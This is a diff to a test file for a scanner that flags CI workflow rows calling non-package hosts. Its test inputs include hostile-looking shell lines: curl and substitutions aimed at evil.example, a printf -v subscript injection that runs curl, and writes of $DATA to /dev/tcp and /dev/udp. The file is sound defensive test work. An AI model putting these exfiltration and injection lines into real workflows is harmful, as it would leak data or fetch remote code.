@@ -762,8 +762,8 @@ const HOSTILE: { name: string; diff: string; expect: string | null }[] = [
   {
     name: "URL_AUTHORITY wss scheme run",
     diff: diffOf(WF, [`      - run: curl ${"wss://".repeat(N)}`]),
-    // The authority runs to the first `/`, so each `wss://` reads host `wss`.
-    expect: "the host `wss` is not a package host",
+    // The final `wss://` is now read too, and its empty authority fails closed.
+    expect: "a host could not be read",
   },
   {
     // Stays under the 253 cap so it reaches HOST_TLD: 60 characters after `xn--`
@@ -2461,6 +2461,351 @@ Deno.test("a URL written directly after a skipped file:// is still read (PR #594
   );
 });
 
+for (const scheme of ["http", "https", "ftp", "rsync"]) {
+  Deno.test(`adjacent URLs after an allowed ${scheme} authority report the second host`, () => {
+    for (
+      const authority of [
+        "registry.npmjs.org:443",
+        "localhost:8080",
+        "127.0.0.1:8000",
+        "[::1]:8080",
+      ]
+    ) {
+      for (const separator of [";", "&&", "|"]) {
+        const prefix = `URL=${scheme}://${authority}${separator}NEXT=`;
+        expectFinding(
+          diffOf(WF, [`      - run: ${prefix}https://evil.example/x`]),
+          WF,
+          2,
+          "the host `evil.example` is not a package host",
+        );
+        expectSilent(diffOf(WF, [
+          `      - run: ${prefix}https://registry.npmjs.org/x`,
+        ]));
+      }
+    }
+  });
+}
+
+Deno.test("adjacent URLs are read inside run and key-shaped script block rows", () => {
+  const urls = "https://registry.npmjs.org:443;https://evil.example/x";
+  expectFinding(
+    diffOf(WF, ["      - run: |", `          URL=${urls}`]),
+    WF,
+    3,
+    "the host `evil.example` is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - uses: actions/github-script@v7",
+      "        with:",
+      "          script: |",
+      `            name: '${urls}',`,
+    ]),
+    WF,
+    5,
+    "the host `evil.example` is not a package host",
+  );
+});
+
+Deno.test("adjacent URLs in metadata, comments and print-only rows stay silent", () => {
+  const urls = "https://registry.npmjs.org:443:https://evil.example/x";
+  for (
+    const rows of [
+      [`      - name: ${urls}`],
+      ["        env:", `          URL: ${urls}`],
+      ["        with:", `          url: ${urls}`],
+      ["      - run: |", `          # ${urls}`],
+      [`      - run: echo '${urls}'`],
+      [`      - run: printf '%s' '${urls}'`],
+      ["        body: |", `          ${urls}`],
+    ]
+  ) {
+    expectSilent(diffOf(WF, rows));
+  }
+});
+
+for (const command of ["echo", "printf '%s'"]) {
+  for (const separator of [";", "&&", "|"]) {
+    Deno.test(`${command} keeps quoted ${separator} between adjacent URLs print-only`, () => {
+      for (const quote of ["'", '"']) {
+        for (const next of ["", "curl "]) {
+          const body =
+            `${command} ${quote}https://registry.npmjs.org:443${separator}${next}https://evil.example/x${quote}`;
+          for (const path of [WF, ".github/actions/check/action.yml"]) {
+            expectSilent(diffOf(path, [`      - run: ${body}`]));
+            expectSilent(diffOf(path, ["      - run: |", `          ${body}`]));
+          }
+        }
+      }
+    });
+  }
+}
+
+Deno.test("real separators after printing still expose adjacent URL commands", () => {
+  for (const command of ["echo", "printf '%s'"]) {
+    for (const separator of [";", "&&", "|"]) {
+      for (const next of ["", "curl "]) {
+        expectFinding(
+          diffOf(WF, [
+            `      - run: ${command} 'https://registry.npmjs.org:443'${separator}${next}https://evil.example/x`,
+          ]),
+          WF,
+          2,
+          "the host `evil.example` is not a package host",
+        );
+      }
+      expectSilent(diffOf(WF, [
+        `      - run: ${command} 'https://registry.npmjs.org:443'${separator}${command} 'https://evil.example/x'`,
+      ]));
+    }
+  }
+});
+
+Deno.test("literal parentheses and substitution text in quoted prints stay silent", () => {
+  for (const command of ["echo", "printf '%s'"]) {
+    for (const quote of ["'", '"']) {
+      expectSilent(diffOf(WF, [
+        `      - run: ${command} ${quote}https://registry.npmjs.org:443;https://evil.example/a(b${quote}`,
+      ]));
+    }
+    expectSilent(diffOf(WF, [
+      `      - run: ${command} 'https://registry.npmjs.org:443;$(curl https://evil.example/x)'`,
+    ]));
+    expectSilent(diffOf(WF, [
+      `      - run: ${command} 'https://registry.npmjs.org:443;\`curl https://evil.example/x\`'`,
+    ]));
+  }
+});
+
+Deno.test("printing with substitutions still judges the executed commands", () => {
+  for (
+    const body of [
+      'echo "$(curl https://registry.npmjs.org:443;curl https://evil.example/x)"',
+      'printf "%s" "`curl https://registry.npmjs.org:443;curl https://evil.example/x`"',
+      "echo https://registry.npmjs.org:443 > >(curl https://evil.example/x)",
+      "printf '%s' https://registry.npmjs.org:443 <(curl https://evil.example/x)",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${body}`]),
+      WF,
+      2,
+      "the host `evil.example` is not a package host",
+    );
+  }
+});
+
+Deno.test("a printf that can assign to a variable is not a print-only row (Issue #5977)", () => {
+  // Bash expands the subscript of an array named to `printf -v`, so the
+  // substitution runs although it is written inside single quotes.
+  const destination = "'a[$(curl https://evil.example/x)]'";
+  for (
+    const command of [
+      `printf -v ${destination} x`,
+      `printf -v${destination} x`,
+      `printf '-v' ${destination} x`,
+      `printf "$OPTION" ${destination} x`,
+      `printf $'-v' ${destination} x`,
+      `printf \\-v ${destination} x`,
+      `printf {-v,${destination}} x`,
+      `command printf -v ${destination} x`,
+      `echo ok; printf -v ${destination} x`,
+    ]
+  ) {
+    for (
+      const rows of [
+        [`      - run: ${command}`],
+        ["      - run: |", `          ${command}`],
+      ]
+    ) {
+      expectFinding(
+        diffOf(WF, rows),
+        WF,
+        rows.length + 1,
+        "the host `evil.example` is not a package host",
+      );
+    }
+  }
+  for (
+    const command of [
+      `printf '%s' ${destination}`,
+      `printf -- ${destination}`,
+      `printf ${destination}`,
+      `echo -v ${destination}`,
+    ]
+  ) expectSilent(diffOf(WF, [`      - run: ${command}`]));
+});
+
+Deno.test("printing into a network device is still a network call (Issue #5977)", () => {
+  for (
+    const command of [
+      'echo "$DATA" > /dev/tcp/evil.example/443',
+      "printf '%s' \"$DATA\" >/dev/tcp/203.0.113.9/80",
+      'echo "first; second" > /dev/udp/evil.example/53',
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${command}`]),
+      WF,
+      2,
+      "no literal host could be read",
+    );
+  }
+  expectSilent(diffOf(WF, ['      - run: echo "first; second" > notes.txt']));
+});
+
+/** The rows of a block step: its opener, then each shell line. */
+const blockOf = (lines: string[], opener = "run: |") => [
+  `      - ${opener}`,
+  ...lines.map((l) => `          ${l}`),
+];
+
+Deno.test("quoted separators in a YAML-quoted run value stay print-only (Issue #6061)", () => {
+  for (
+    const run of [
+      "echo 'https://evil.example/x;tail'",
+      `"echo 'https://evil.example/x;tail'"`,
+      `'echo "https://evil.example/x;tail"'`,
+      "'echo ''https://evil.example/x;tail'''",
+      String.raw`"echo \"https://evil.example/x;tail\""`,
+      `"printf '%s' 'https://evil.example/x|curl y' && echo done"`,
+    ]
+  ) {
+    expectSilent(diffOf(WF, [`      - run: ${run}`]));
+  }
+});
+
+Deno.test("a YAML-quoted run value is read as the commands it holds (Issue #6061)", () => {
+  // The path's last segment must not be taken for the command's name.
+  for (
+    const run of [
+      '"curl https://evil.example/echo"',
+      "'curl https://evil.example/printf'",
+      '"echo a; curl https://evil.example/echo"',
+      '"echo a; curl https://evil.example/echo" # note',
+      "'echo ''a;b''; curl https://evil.example/echo'",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      "the host `evil.example` is not a package host",
+    );
+  }
+});
+
+Deno.test("a quoted separator is text only where the row is known to start outside quotes (Issue #6061)", () => {
+  const reopened = "echo '; curl https://evil.example/x; echo '";
+  const printed = "echo 'see;curl https://evil.example/x'";
+  const cases: [string[], number][] = [
+    // The first quote on the row closes a string an earlier row opened.
+    [blockOf(["X='", reopened, "'"]), 4],
+    [blockOf(["cat <<EOF", "don't", "EOF", "X='", reopened, "'"]), 7],
+    [blockOf([String.raw`X=$'\'' Y='`, reopened, "'"]), 4],
+    [blockOf(["echo ${X:- # '}", reopened, "'"]), 4],
+    [[`      - run: "X='`, `          run: ${reopened}`, `          '"`], 3],
+    // No opener is visible, so the quote state is unknown.
+    [[`          ${reopened}`], 2],
+    // The row continues the command above it, which runs its arguments.
+    [blockOf(["eval", printed], "run: >"), 4],
+    // A script body has other quoting rules.
+    [blockOf([printed], "script: |"), 3],
+    // What is printed is fed to the command on the next row.
+    [blockOf([`${printed} |`, "sh"]), 3],
+    [blockOf([`${printed} |&`, "sh"]), 3],
+    // A plain value continues on a deeper row, which reads what is printed.
+    [[`      - run: ${printed}`, "          | sh"], 2],
+    // A blank after the backslash: the next row is a command of its own.
+    [blockOf([`${printed} \\ `, "; curl https://evil.example/x"]), 3],
+    // The `#` inside the expansion is not a comment.
+    [blockOf(["echo ${X:- # y}; curl https://evil.example/x"]), 3],
+  ];
+  for (const [rows, line] of cases) {
+    expectFinding(
+      diffOf(WF, rows),
+      WF,
+      line,
+      "the host `evil.example` is not a package host",
+    );
+  }
+  // A context row that continues onto the added one.
+  expectFinding(
+    [
+      `diff --git a/${WF} b/${WF}`,
+      "index 1111111..2222222 100644",
+      `--- a/${WF}`,
+      `+++ b/${WF}`,
+      "@@ -1,2 +1,3 @@",
+      "       - run: |",
+      "           eval \\",
+      `+          ${printed}`,
+      "",
+    ].join("\n"),
+    WF,
+    3,
+    "the host `evil.example` is not a package host",
+  );
+});
+
+Deno.test("quoted separators stay print-only after closed rows of the same block (Issue #6061)", () => {
+  const printed = "echo 'https://evil.example/x;tail'";
+  for (
+    const before of [
+      [],
+      ["make"],
+      ["# don't stop", "make"],
+      [`echo "it's ready"`],
+      ["make \\", "  all"],
+      ["X=$'it\\'s'"],
+      ["make |", "  cat"],
+    ]
+  ) {
+    expectSilent(diffOf(WF, blockOf([...before, printed])));
+  }
+  // A block's open quote ends with the block.
+  expectSilent(
+    diffOf(WF, [...blockOf(["X='"]), `      - run: ${printed}`]),
+  );
+});
+
+Deno.test("single URLs keep port, package-host, loopback and file readings", () => {
+  for (const scheme of ["https", "ftp", "rsync"]) {
+    for (
+      const authority of [
+        "registry.npmjs.org:443",
+        "localhost:8080",
+        "127.0.0.1:8000",
+        "[::1]:8080",
+      ]
+    ) {
+      expectSilent(diffOf(WF, [`      - run: URL=${scheme}://${authority}/x`]));
+    }
+    expectFinding(
+      diffOf(WF, [`      - run: URL=${scheme}://evil.example:8443/x`]),
+      WF,
+      2,
+      "the host `evil.example` is not a package host",
+    );
+  }
+  expectSilent(diffOf(WF, ["      - run: URL=file://evil.example/x"]));
+});
+
+Deno.test("a network command still judges its target by the first URL", () => {
+  expectFinding(
+    diffOf(WF, [
+      "      - run: curl 'ftp://registry.npmjs.org:21;https://registry.npmjs.org:443'",
+    ]),
+    WF,
+    2,
+    "of `curl` is not an http(s) URL on a package or loopback host",
+  );
+  expectSilent(diffOf(WF, [
+    "      - run: curl 'https://registry.npmjs.org:443;ftp://registry.npmjs.org:21'",
+  ]));
+});
+
 Deno.test("a colon-separated literal is an IPv6 host only when it has an IPv6 shape (PR #5941 review)", () => {
   // Clock times: three groups and no `::` is not an IPv6 address.
   expectSilent(diffOf(WF, ['      - run: START="08:00:00" ./nightly.sh']));
@@ -2484,7 +2829,7 @@ Deno.test("a colon-separated literal is an IPv6 host only when it has an IPv6 sh
     diffOf(WF, ['      - run: HOST="2001:db8::1" ./deploy.sh']),
     WF,
     2,
-    "the quoted value `[2001:db8::1]` assigned to a variable reads as a host that is not a package host",
+    "the value `[2001:db8::1]` assigned to a variable reads as a host that is not a package host",
   );
 });
 
@@ -2640,7 +2985,7 @@ Deno.test("an escaped quote around an assigned host fires with the assigned-valu
     ]),
     WF,
     2,
-    "the quoted value `evil.example` assigned to a variable reads as a host that is not a package host",
+    "the value `evil.example` assigned to a variable reads as a host that is not a package host",
   );
 });
 
@@ -2655,16 +3000,26 @@ Deno.test("an escaped quote around a package host or loopback literal stays sile
   ]));
 });
 
-Deno.test("dotted quoted arguments of commands that name no host are silent", () => {
-  expectSilent(diffOf(WF, ['      - run: dotnet test "MyApp.Tests"']));
-  expectSilent(diffOf(WF, ['      - run: npm pkg get "scripts.build"']));
-  expectSilent(diffOf(WF, ['      - run: grep -q "foo.bar" x']));
-  expectSilent(
-    diffOf(WF, [
-      `      - run: invalidation="$(aws cloudfront create-invalidation --distribution-id "$D" --paths '/*' --query 'Invalidation.Id' --output text)"`,
-    ]),
-  );
-  expectSilent(diffOf(WF, ["      - run: dir=\"$(dirname 'foo.bar')\""]));
+Deno.test("ambiguous dotted shell arguments fail closed whatever program they name", () => {
+  for (
+    const [run, host] of [
+      ['dotnet test "MyApp.Tests"', "myapp.tests"],
+      ['npm pkg get "scripts.build"', "scripts.build"],
+      ['grep -q "foo.bar" x', "foo.bar"],
+      [
+        `invalidation="$(aws cloudfront create-invalidation --distribution-id "$D" --paths '/*' --query 'Invalidation.Id' --output text)"`,
+        "invalidation.id",
+      ],
+      ["dir=\"$(dirname 'foo.bar')\"", "foo.bar"],
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      `the shell argument \`${host}\` reads as a host that is not a package host`,
+    );
+  }
 });
 
 Deno.test("a quoted host on a later row of a multi-line call fires", () => {
@@ -2724,7 +3079,7 @@ Deno.test("a non-call parenthesis closed on a later row of a hunk does not hide 
 });
 
 Deno.test("a hunk starting on a command with no unmatched closing parenthesis is silent", () => {
-  expectSilent(hunkFromLine(WF, 10, ['          dotnet test "MyApp.Tests"']));
+  expectSilent(hunkFromLine(WF, 10, ['          [ "$NAME" = "MyApp.Tests" ]']));
 });
 
 Deno.test("a call closed on an earlier row or left open on a name row is not carried into the next row", () => {
@@ -2732,16 +3087,16 @@ Deno.test("a call closed on an earlier row or left open on a name row is not car
     "      - run: |",
     '          python -c "import x; x.open_conn(',
     "            'safe', 443)\"",
-    '          dotnet test "MyApp.Tests"',
+    '          [ "$NAME" = "MyApp.Tests" ]',
   ]));
   expectSilent(diffOf(WF, [
     "      - name: Upload the report(",
-    '        run: dotnet test "MyApp.Tests"',
+    '        run: [ "$NAME" = "MyApp.Tests" ]',
   ]));
 });
 
 const ASSIGNED_HOST =
-  "the quoted value `evil.example` assigned to a variable reads as a host that is not a package host";
+  "the value `evil.example` assigned to a variable reads as a host that is not a package host";
 
 Deno.test("a quoted host assigned to a variable fires", () => {
   expectFinding(
@@ -3095,4 +3450,407 @@ Deno.test("an option the command's table does not list fails closed when it carr
   ) {
     expectSilent(diffOf(WF, ["      - run: |", `          ${run}`]));
   }
+});
+
+for (
+  const [shape, rows, line] of [
+    ["inline", ["      - run: HOST=evil.example ./send-report"], 2],
+    ["standalone", ["      - run: HOST=evil.example"], 2],
+    ["wrapped shell", [
+      '      - run: bash -c "HOST=evil.example ./send-report"',
+    ], 2],
+    ["export", ["      - run: export HOST=evil.example"], 2],
+    ["env prefix", ["      - run: env HOST=evil.example ./send-report"], 2],
+    [
+      "after separator",
+      ["      - run: true; HOST=evil.example ./send-report"],
+      2,
+    ],
+    ["run block", ["      - run: |", "          HOST=evil.example"], 3],
+    ["script block", ["      - script: >", "          HOST=evil.example"], 3],
+    ["continued value", [
+      "      - run: |",
+      "          HOST=evil.example \\",
+      "            ./send-report",
+    ], 3],
+    ["continued assignment", [
+      "      - run: |",
+      "          env \\",
+      "            HOST=evil.example ./send-report",
+    ], 3],
+  ] as const
+) {
+  Deno.test(`unquoted shell assignment: ${shape} (Issue #5975)`, () => {
+    expectFinding(
+      diffOf(WF, [...rows]),
+      WF,
+      line,
+      "the value `evil.example` assigned to a variable reads as a host that is not a package host",
+    );
+  });
+}
+
+for (
+  const [literal, host] of [
+    ["evil.example", "evil.example"],
+    ['"evil.example"', "evil.example"],
+    ["'evil.example'", "evil.example"],
+    ["203.0.113.9:443", "203.0.113.9"],
+    ["[2001:db8::9]:443", "[2001:db8::9]"],
+    ["evil.xn--p1ai", "evil.xn--p1ai"],
+    ['evil."example"', "evil.example"],
+  ]
+) {
+  for (
+    const [shape, rows, line] of [
+      ["inline", [`      - run: ./send-report ${literal}`], 2],
+      [
+        "run block",
+        ["      - run: |", `          ./send-report ${literal}`],
+        3,
+      ],
+      ["script block", [
+        "      - script: >",
+        `          ./send-report ${literal}`,
+      ], 3],
+      ["continuation", [
+        "      - run: |",
+        "          ./send-report \\",
+        `            ${literal}`,
+      ], 3],
+    ] as const
+  ) {
+    Deno.test(`literal shell argument: ${literal}, ${shape} (Issue #5975)`, () => {
+      expectFinding(
+        diffOf(WF, [...rows]),
+        WF,
+        line,
+        `the shell argument \`${host}\` reads as a host that is not a package host`,
+      );
+    });
+  }
+}
+
+Deno.test("shell host look-alikes keep their exclusions (Issue #5975)", () => {
+  for (
+    const value of [
+      "1.2.3",
+      "v1.2.3",
+      "deno.json",
+      "notes.txt",
+      "page.html",
+      "main.c",
+      "clip.mp4",
+      "archive.7z",
+      "registry.npmjs.org",
+      "127.0.0.1",
+      "localhost",
+      "[::1]:443",
+      "::1",
+      "$HOST",
+      "08:00:00",
+    ]
+  ) {
+    expectSilent(diffOf(WF, [`      - run: HOST=${value} ./send-report`]));
+    expectSilent(diffOf(WF, [`      - run: ./send-report ${value}`]));
+    expectSilent(
+      diffOf(WF, [
+        "      - run: |",
+        "          ./send-report \\",
+        `            "${value}"`,
+      ]),
+    );
+  }
+  for (
+    const row of [
+      "      - run: echo evil.example",
+      '      - run: printf "%s" "evil.example"',
+      "      - run: HOST=evil.example echo hello",
+      "      - run: ./send-report notes.txt # evil.example HOST=evil.example",
+      "      - run: true # ./send-report evil.example; HOST=evil.example",
+      "      - run: HOST='evil.example suffix' ./send-report",
+
+      "      - run: ./send-report notes.txt > evil.example",
+      '      - run: if [[ "$HOST" == "evil.example" ]]; then true; fi',
+      '      - run: test "$HOST" = evil.example',
+      "      - name: ./send-report evil.example",
+      "        env:",
+      "          HOST: evil.example",
+      "      # ./send-report evil.example HOST=evil.example",
+    ]
+  ) expectSilent(diffOf(WF, [row]));
+  expectSilent(
+    diffOf(WF, [
+      "      - body: |",
+      "          ./send-report evil.example",
+      "          HOST=evil.example",
+    ]),
+  );
+});
+
+Deno.test("shell assignment parsing keeps the whole value and its origin (Issue #5975)", () => {
+  for (
+    const run of [
+      'HOST=evil."example" ./send-report',
+      'HOST="evil.example" ./send-report',
+      "readonly HOST=evil.example",
+      "local HOST=evil.example",
+      "declare -x HOST=evil.example",
+      "typeset HOST=evil.example",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      "the value `evil.example` assigned to a variable reads as a host that is not a package host",
+    );
+  }
+  for (
+    const run of [
+      "./send-report -- peer.example",
+      String.raw`./send-report peer\.example`,
+      "true; ./send-report peer.example",
+      "./send-report --unknown peer.example",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      "the shell argument `peer.example` reads as a host that is not a package host",
+    );
+  }
+  for (
+    const run of [
+      "HOST='peer.example suffix' ./send-report",
+      "HOST='safe PEER=evil.example' ./send-report",
+      "HOST='safe PEER=evil.example suffix' ./send-report",
+      'HOST="safe PEER=evil.example suffix" ./send-report',
+      'HOST="safe PEER=evil.example" ./send-report',
+      'HOST="peer.example suffix" ./send-report',
+      "HOST=peer.example/suffix ./send-report",
+      "./send-report 'peer.example suffix'",
+      "./send-report --unknown=peer.example",
+    ]
+  ) expectSilent(diffOf(WF, [`      - run: ${run}`]));
+});
+
+for (
+  const [shape, run] of [
+    ["assignment", 'VALUE="peer.example; suffix" ./send-report'],
+    ["positional argument", './send-report "safe; tool peer.example"'],
+    ["comparison", 'test -n "safe; tool peer.example"'],
+  ]
+) {
+  Deno.test(`quoted shell delimiters stay inside the ${shape} (Issue #5975)`, () => {
+    expectSilent(diffOf(WF, [`      - run: ${run}`]));
+    expectSilent(diffOf(WF, ["      - run: |", `          ${run}`]));
+    expectSilent(diffOf(WF, ["      - script: |", `          ${run}`]));
+  });
+}
+
+Deno.test("literal shell delimiters respect quoting and escapes (Issue #5975)", () => {
+  for (const delimiter of [";", "&", "|", "(", "`"]) {
+    for (
+      const run of [
+        `VALUE='peer.example${delimiter} suffix' ./send-report`,
+        `./send-report 'safe${delimiter} tool peer.example'`,
+        `test -n 'safe${delimiter} tool peer.example'`,
+        `VALUE=peer.example\\${delimiter}suffix ./send-report`,
+        `./send-report safe\\${delimiter}tool peer.example/suffix`,
+        `test -n safe\\${delimiter} tool peer.example`,
+      ]
+    ) expectSilent(diffOf(WF, [`      - run: ${run}`]));
+  }
+  for (const delimiter of [";", "&&", "||", "|"]) {
+    expectFinding(
+      diffOf(WF, [
+        `      - run: test -n "safe; tool peer.example" ${delimiter} ./send-report peer.example`,
+      ]),
+      WF,
+      2,
+      "the shell argument `peer.example` reads as a host",
+    );
+    expectFinding(
+      diffOf(WF, [
+        `      - run: ./send-report "safe; tool peer.example" ${delimiter} VALUE=peer.example ./send-report`,
+      ]),
+      WF,
+      2,
+      "the value `peer.example` assigned to a variable reads as a host",
+    );
+  }
+  for (
+    const run of [
+      './send-report "$(tool peer.example)"',
+      './send-report "safe $(tool peer.example) suffix"',
+      "./send-report `tool peer.example`",
+      "(./send-report peer.example)",
+      './send-report "safe; tool peer.example" peer.example',
+      'VALUE="peer.example; suffix" ./send-report peer.example',
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      "the shell argument `peer.example` reads as a host",
+    );
+  }
+});
+
+Deno.test("shell redirections are not command separators (Issue #5975)", () => {
+  for (
+    const redirect of [
+      "&> peer.example",
+      "&>peer.example",
+      "&>> peer.example",
+      ">& peer.example",
+      ">| peer.example",
+      "2>&1",
+      "2>&1 > peer.example",
+    ]
+  ) {
+    expectSilent(diffOf(WF, [`      - run: ./tool ${redirect}`]));
+    // A host argument beside the redirection is still a destination.
+    expectFinding(
+      diffOf(WF, [`      - run: ./tool ${redirect} evil.example`]),
+      WF,
+      2,
+      "the shell argument `evil.example` reads as a host",
+    );
+  }
+  expectFinding(
+    diffOf(WF, ["      - run: ./tool & ./send-report evil.example"]),
+    WF,
+    2,
+    "the shell argument `evil.example` reads as a host",
+  );
+});
+
+Deno.test("an assignment is judged on its whole value, substitutions included (Issue #5975)", () => {
+  for (
+    const value of [
+      "report.name$(date +%s).txt",
+      "report.name`date +%s`.txt",
+      '"report.name$(date +%s).txt"',
+      '"report.name $(date +%s)"',
+      "$(date +%s)report.name",
+    ]
+  ) {
+    expectSilent(diffOf(WF, [`      - run: VALUE=${value} ./tool`]));
+    expectSilent(diffOf(WF, [`      - run: export VALUE=${value}`]));
+    // The command after the assignment keeps its own arguments.
+    expectFinding(
+      diffOf(WF, [`      - run: VALUE=${value} ./tool evil.example`]),
+      WF,
+      2,
+      "the shell argument `evil.example` reads as a host",
+    );
+  }
+  expectFinding(
+    diffOf(WF, ["      - run: VALUE=x$(date) HOST=evil.example ./tool"]),
+    WF,
+    2,
+    "the value `evil.example` assigned to a variable reads as a host",
+  );
+  expectFinding(
+    diffOf(WF, ["      - run: VALUE=x$(HOST=evil.example date) ./tool"]),
+    WF,
+    2,
+    "the value `evil.example` assigned to a variable reads as a host",
+  );
+});
+
+Deno.test("text after a substitution belongs to the enclosing argument (Issue #5975)", () => {
+  for (
+    const run of [
+      './tool "prefix $(true) peer.example"',
+      './tool "prefix $(true) then peer.example"',
+      './tool "prefix `true` then peer.example"',
+      './tool "prefix $((1 + 2)) then peer.example"',
+      './tool "$(tool $(true) notes.txt) then peer.example"',
+    ]
+  ) expectSilent(diffOf(WF, [`      - run: ${run}`]));
+  for (
+    const run of [
+      './tool "prefix $(send evil.example) suffix"',
+      './tool "prefix $(true) suffix" evil.example',
+      './tool "prefix $(true) suffix"; ./send evil.example',
+      './tool "$(tool $(send evil.example))"',
+      "./tool <(true) evil.example",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${run}`]),
+      WF,
+      2,
+      "the shell argument `evil.example` reads as a host",
+    );
+  }
+});
+
+Deno.test("shell positional reads fail closed at their shared budget (Issue #5975)", () => {
+  expectSilent(diffOf(WF, ["      - run: ./send-report $(tool notes.txt)"]));
+  expectFinding(
+    diffOf(WF, [
+      `      - run: ./send-report ${"tool $(".repeat(1000)}notes.txt${
+        ")".repeat(1000)
+      }`,
+    ]),
+    WF,
+    2,
+    "starts more nested commands on this row than the scan reads",
+  );
+  expectFinding(
+    diffOf(WF, [
+      `      - run: ${"V=$(".repeat(1000)}notes.txt${")".repeat(1000)}`,
+    ]),
+    WF,
+    2,
+    "this row nests more assignments than the scan reads",
+  );
+});
+
+Deno.test("runtime expressions inside shell groups are not literal hosts (Issue #5975)", () => {
+  for (
+    const run of [
+      ".github/scripts/deno-test-shard.sh $(( ${{ matrix.shard }} - 1 )) 4",
+      "./send-report $(tool ${{ matrix.peer }})",
+      './send-report ${{ format("{0}; invoke {1}", matrix.peer, matrix.name) }}',
+      "HOST=${{ matrix.peer }} ./send-report",
+    ]
+  ) expectSilent(diffOf(WF, [`      - run: ${run}`]));
+  expectFinding(
+    diffOf(WF, [
+      "      - run: ./send-report $(( ${{ matrix.shard }} - 1 )) evil.example",
+    ]),
+    WF,
+    2,
+    "the shell argument `evil.example` reads as a host that is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, ["      - run: ./send-report ${{ format('evil.example') }}"]),
+    WF,
+    2,
+    "the quoted call argument `evil.example` reads as a host that is not a package host",
+  );
+});
+
+Deno.test("unclosed GitHub expressions fail closed during shell literal reads (Issue #5975)", () => {
+  for (
+    const expression of ["${{ matrix.peer", "${{".repeat(10000) + "matrix.peer"]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ./send-report ${expression}`]),
+      WF,
+      2,
+      "a GitHub expression never closes, so shell host literals after it are not checked",
+    );
+  }
+  expectSilent(diffOf(WF, ["      - run: ./send-report ${{ matrix.peer }}"]));
+  expectSilent(
+    diffOf(WF, ["      - run: ./send-report notes.txt # ${{ matrix.peer"]),
+  );
 });
